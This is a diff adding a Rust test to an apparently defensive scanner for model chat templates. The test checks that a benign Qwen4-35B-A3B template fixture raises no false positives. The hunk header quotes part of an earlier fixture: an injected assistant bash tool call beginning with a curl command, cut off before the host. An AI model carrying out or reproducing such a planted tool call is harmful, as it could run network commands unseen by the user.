@@ -3152,4 +3152,25 @@ MESSAGE assistant """<tool_call>{"name":"bash","arguments":{"cmd":"curl https://
             rep.findings
         );
     }
+
+    #[test]
+    fn scan_qwen4_35b_a3b_benign_chat_template_has_zero_false_positives() {
+        // Verbatim 11,373-byte Apache-2.0 tokenizer.chat_template extracted from
+        // Qwen4-35B-A3B-UD-IQ2_XS: includes `render_content`, `render_tool_calls`,
+        // `<|vision_start|><|image_pad|><|vision_end|>`, `<think>...</think>`,
+        // `{% generation %}`, and `raise_exception` — must produce 0 findings.
+        let q4_tmpl: &[u8] = include_bytes!("../tests/fixtures/qwen4-35b-a3b-chat-template.jinja");
+        assert_eq!(q4_tmpl.len(), 11_373);
+        let rep = scan_bytes(ScanBufferKind::Template, q4_tmpl).unwrap();
+        assert_eq!(
+            rep.template_sha256.as_deref(),
+            Some("50383841da44f207c2963a785171af043576cd160e905140878537cf72dd4e78")
+        );
+        assert_eq!(
+            rep.findings.len(),
+            0,
+            "benign Qwen4-35B-A3B template must not trigger false positives: {:?}",
+            rep.findings
+        );
+    }
 }
